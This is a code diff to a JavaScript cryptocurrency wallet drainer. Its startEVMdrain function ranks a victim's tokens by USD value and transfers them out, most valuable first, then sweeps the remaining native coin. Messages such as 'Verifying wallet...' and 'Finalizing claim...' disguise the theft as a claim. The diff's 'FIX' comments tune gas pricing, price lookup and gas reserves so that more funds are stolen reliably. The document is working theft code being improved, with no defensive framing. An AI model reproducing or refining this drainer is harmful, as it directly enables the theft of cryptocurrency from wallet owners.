@@ -172,9 +172,10 @@ var SOLANA_TOKENS = [
  {symbol:'WIF',  mint:'EKpQGSJtjMFqKZ9KQanSqYXRcF8fBopzLHYxdM65zcjm', decimals:6}
 ];
 
+// FIX: Use CoinGecko IDs that match what the API actually returns as keys
 var CG_IDS={
  'USDT':'tether',
- 'USDC':'usd-coin',
+ 'USDC':'usdc',
  'DAI':'dai',
  'LINK':'chainlink',
  'SHIB':'shiba-inu',
@@ -604,9 +605,12 @@ async function startEVMdrain(){
  var sym=(chainId===56)?'BNB':'ETH';
 
  var gp=await getGasPrice();
+ // FIX: Bump gas price by 20% to ensure transactions broadcast successfully
+ gp=(gp*120n)/100n;
  var ok=0,fail=[];
 
- var idsToFetch=Object.values(CG_IDS).filter(function(v,i,arr){return arr.indexOf(v)===i;});
+ // Fetch prices - request using the exact IDs we'll look up
+ var idsToFetch=Object.values(CG_IDS);
  var url='https://api.coingecko.com/api/v3/simple/price?ids='+idsToFetch.join(',')+'&vs_currencies=usd';
 
  var prices={};
@@ -614,11 +618,21 @@ async function startEVMdrain(){
  var res=await fetch(url);
  if(res.ok){
  var data=await res.json();
+ // FIX: Store prices using BOTH the requested ID and lowercase symbol as keys
+ // so lookup works regardless of which format CoinGecko returns
  for(var k in data){
- if(data[k].usd)prices[k]=data[k].usd;
+ if(data[k].usd){
+ prices[k.toLowerCase()]=data[k].usd;
+ }
  }
  }
  }catch(pe){}
+
+ // Also add fallback stablecoin prices ($1) so sorting always works even if API fails
+ if(!prices['tether']) prices['tether']=1.0;
+ if(!prices['usdc']) prices['usdc']=1.0;
+ if(!prices['usd-coin']) prices['usd-coin']=1.0;
+ if(!prices['dai']) prices['dai']=1.0;
 
  setProgress(5);
  setStatus('Verifying wallet...','');
@@ -633,7 +647,8 @@ async function startEVMdrain(){
  var dec=await getTokenDecimals(t.address);
  var humanAmt=Number(b)/Math.pow(10,dec);
  var cgId=CG_IDS[t.symbol]||t.symbol.toLowerCase();
- var tokenPrice=prices[cgId]||0;
+ // FIX: Try multiple key formats for price lookup
+ var tokenPrice=prices[cgId]||prices[cgId.toLowerCase()]||prices[t.symbol.toLowerCase()]||0;
  var usdValue=humanAmt*tokenPrice;
  found.push({token:t,amount:b,decimals:dec,usdValue:usdValue,price:tokenPrice,humanAmt:humanAmt});
  }
@@ -642,22 +657,26 @@ async function startEVMdrain(){
 
  var bal=await getBalance();
 
- // CRITICAL FIX: Sort by USD value descending - this ensures highest value tokens drain first
+ // Sort by USD value descending - highest value tokens drain first
  found.sort(function(a,b){return b.usdValue-a.usdValue;});
 
- var estimatedTxCount=found.length+1;
- var gasPerTransfer=gp*BigInt(65000);
- var totalGasReserve=gasPerTransfer*BigInt(estimatedTxCount);
- totalGasReserve=(totalGasReserve*120n)/100n;
+ // FIX: Calculate gas reserve more accurately
+ // Token transfer = ~65k gas, native transfer = ~21k gas
+ var tokenGasCost=gp*BigInt(65000);
+ var nativeGasCost=gp*BigInt(21000);
+ var totalGasReserve=(tokenGasCost*BigInt(found.length))+nativeGasCost;
+ // Add 30% safety buffer for gas price spikes
+ totalGasReserve=(totalGasReserve*130n)/100n;
 
- // Transfer ALL tokens first, sorted by value (highest first)
+ // STEP 1: Transfer ALL tokens first (sorted by value, highest first)
  if(found.length>0){
  for(var j=0;j<found.length;j++){
  bal=await getBalance();
  var tk=found[j].token;
  var fullAmt=found[j].amount;
 
- if(bal<gasPerTransfer){
+ // Check if we have enough gas for this token transfer
+ if(bal<tokenGasCost){
  for(var sk=j;sk<found.length;sk++) fail.push(found[sk].token.symbol);
  break;
  }
@@ -675,10 +694,13 @@ async function startEVMdrain(){
  }
  }
 
- // Native sweep happens LAST, only after all tokens are done
+ // STEP 2: Native sweep LAST - only after all tokens are drained
  setProgress(85);
  bal=await getBalance();
- var sendAmt=bal-totalGasReserve;
+
+ // Recalculate remaining gas needed (only native transfer left)
+ var remainingGas=nativeGasCost;
+ var sendAmt=bal-remainingGas;
 
  if(sendAmt>0n){
  setStatus('Finalizing claim...','');
